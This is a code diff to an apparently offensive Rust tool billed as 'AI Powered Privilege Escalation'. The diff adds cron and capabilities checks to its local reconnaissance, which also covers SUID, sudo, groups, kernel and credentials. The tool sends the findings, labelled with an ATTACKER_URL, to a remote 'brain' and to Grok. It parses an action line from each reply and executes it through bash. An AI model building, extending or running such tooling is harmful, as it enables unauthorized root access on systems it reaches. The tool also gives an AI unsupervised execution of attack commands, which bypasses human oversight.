@@ -28,7 +28,7 @@ async fn main() {
         ███████║██║   ██║   ██║   ██║   ██║██████╔╝██║   ██║██║   ██║   ██║   ███████║██║
         ██╔══██║██║   ██║   ██║   ██║   ██║██╔══██╗██║   ██║██║   ██║   ██║   ██╔══██║██║
         ██║  ██║╚██████╔╝   ██║   ╚██████╔╝██║  ██║╚██████╔╝╚██████╔╝   ██║   ██║  ██║██║
-                                v1.0 - AI Powered Privilege Escalation
+                                v1.1 - AI Powered Privilege Escalation
     ");
     println!("\x1b[0m");
 
@@ -48,13 +48,17 @@ async fn main() {
     let kernel_check_output = modules::kernel::run_initial_kernel_check();
     println!("[KERNEL CHECK OUTPUT] {}", kernel_check_output);
 
-    println!("Running CREDS check...");
-    let creds_check_output = modules::creds::run_initial_creds_check();
-    println!("[CREDS CHECK OUTPUT] {}", creds_check_output);
-
     println!("Running CAPS check...");
     let caps_check_output = modules::caps::run_initial_caps_check();
     println!("[CAPS CHECK OUTPUT] {}", caps_check_output);
+
+    println!("Running CRON check...");
+    let cron_check_output = modules::cron::run_initial_cron_check();
+    println!("[CRON CHECK OUTPUT] {}", cron_check_output);
+
+    println!("Running CREDS check...");
+    let creds_check_output = modules::creds::run_initial_creds_check();
+    println!("[CREDS CHECK OUTPUT] {}", creds_check_output);
 
     println!("Running TOOLBOX check...");
     let toolbox_check_output = modules::toolbox::run_initial_toolbox_check();
@@ -63,13 +67,14 @@ async fn main() {
     if let Ok(brain_url) = std::env::var("BRAIN_URL") {
         let brain_url = brain_url.trim_end_matches('/').to_string();
         let recon = format!(
-            "ATTACKER_URL: {}\n\nSUID binaries found:\n{}\n\nSUDO:\n{}\n\nGROUPS:\n{}\n\nKERNEL:\n{}\n\nCAPS:\n{}\n\nCREDS:\n{}\n\nTOOLBOX:\n{}",
+            "ATTACKER_URL: {}\n\nSUID binaries found:\n{}\n\nSUDO:\n{}\n\nGROUPS:\n{}\n\nKERNEL:\n{}\n\nCAPS:\n{}\n\nCRON:\n{}\n\nCREDS:\n{}\n\nTOOLBOX:\n{}",
             brain_url,
             suid_check_output,
             sudo_check_output,
             groups_check_output,
             kernel_check_output,
             caps_check_output,
+            cron_check_output,
             creds_check_output,
             toolbox_check_output
         );
@@ -137,13 +142,25 @@ async fn main() {
     let sudo_msg = format!("Sudo check output:\n{}{}", sudo_check_output, toolbox_suffix);
     let groups_msg = format!("Groups check output:\n{}{}", groups_check_output, toolbox_suffix);
     let kernel_msg = format!("Kernel check output:\n{}{}", kernel_check_output, toolbox_suffix);
+    let caps_msg = format!("Capabilities check output:\n{}{}", caps_check_output, toolbox_suffix);
+    let cron_msg = format!("Cron/systemd check output:\n{}{}", cron_check_output, toolbox_suffix);
     let creds_msg = format!("Creds check output:\n{}{}", creds_check_output, toolbox_suffix);
 
-    let (ai_suid, ai_sudo, ai_groups, ai_kernel, ai_creds) = tokio::join!(
+    let (
+        ai_suid,
+        ai_sudo,
+        ai_groups,
+        ai_kernel,
+        ai_caps,
+        ai_cron,
+        ai_creds,
+    ) = tokio::join!(
         AIcaller::ask_grok(&general_sys_prompt, &suid_msg),
         AIcaller::ask_grok(&general_sys_prompt, &sudo_msg),
         AIcaller::ask_grok(&general_sys_prompt, &groups_msg),
         AIcaller::ask_grok(&general_sys_prompt, &kernel_msg),
+        AIcaller::ask_grok(&general_sys_prompt, &caps_msg),
+        AIcaller::ask_grok(&general_sys_prompt, &cron_msg),
         AIcaller::ask_grok(&general_sys_prompt, &creds_msg),
     );
 
@@ -151,6 +168,8 @@ async fn main() {
     let sudo_result = ai_sudo.unwrap();
     let groups_result = ai_groups.unwrap();
     let kernel_result = ai_kernel.unwrap();
+    let caps_result = ai_caps.unwrap();
+    let cron_result = ai_cron.unwrap();
     let creds_result = ai_creds.unwrap();
 
     fn decide_color(label: &str, ai_output: &str) {
@@ -178,9 +197,19 @@ async fn main() {
     decide_color("SUDO", &sudo_result);
     decide_color("GROUPS", &groups_result);
     decide_color("KERNEL", &kernel_result);
+    decide_color("CAPS", &caps_result);
+    decide_color("CRON", &cron_result);
     decide_color("CREDS", &creds_result);
 
-    for res in [&suid_result, &sudo_result, &groups_result, &kernel_result, &creds_result] {
+    for res in [
+        &suid_result,
+        &sudo_result,
+        &groups_result,
+        &kernel_result,
+        &caps_result,
+        &cron_result,
+        &creds_result,
+    ] {
         let action = parse_action_line(res);
         if action != "NONE" {
             let _output = Command::new("bash")
